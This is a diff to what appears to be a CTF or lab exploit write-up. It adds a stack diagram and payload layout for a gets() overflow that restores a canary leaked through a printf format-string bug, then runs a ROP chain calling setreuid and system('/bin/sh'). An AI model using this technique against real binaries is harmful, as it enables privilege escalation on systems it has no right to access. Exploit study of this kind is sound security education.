@@ -55,6 +55,24 @@ gets(rbp-0x60);           // <-- unbounded, canary present
 [0x60] "B"*8          # saved rbp
 [0x68] ROP            # from the return address
 ```
+
+### Stack diagram — frame of `handle_input` at `gets(rbp-0x60)`
+
+```
+ high addr ┌────────────────────────┐
+ off 0x68  │ ROP chain               │ ◄── setreuid(1032,1032); system("/bin/sh")
+           ├────────────────────────┤ ◄── return address
+ off 0x60  │ saved RBP      (8)       │ ◄── b"B"*8
+ off 0x58  │ stack canary   (8)       │ ◄── p64(canary)  ← leaked in trace_query via printf %15$p
+           ├────────────────────────┤        (a *different* function, run earlier in main)
+ off 0x00  │ buf (to canary = 88)    │ ◄── b"A"*0x58   gets() ▲  (first 4B non-command → returns)
+ low addr  └────────────────────────┘
+
+payload = b"A"*0x58 + p64(canary) + b"B"*8 + rop
+```
+
+The canary is process-global (TLS), which is what lets a leak in `trace_query` be
+restored in `handle_input` even though the two bugs live in different functions.
 First 4B non-command (`"AAAA"`) → `puts` → `handle_input` returns → ROP.
 
 **ROP** (`main` has no `setreuid`):
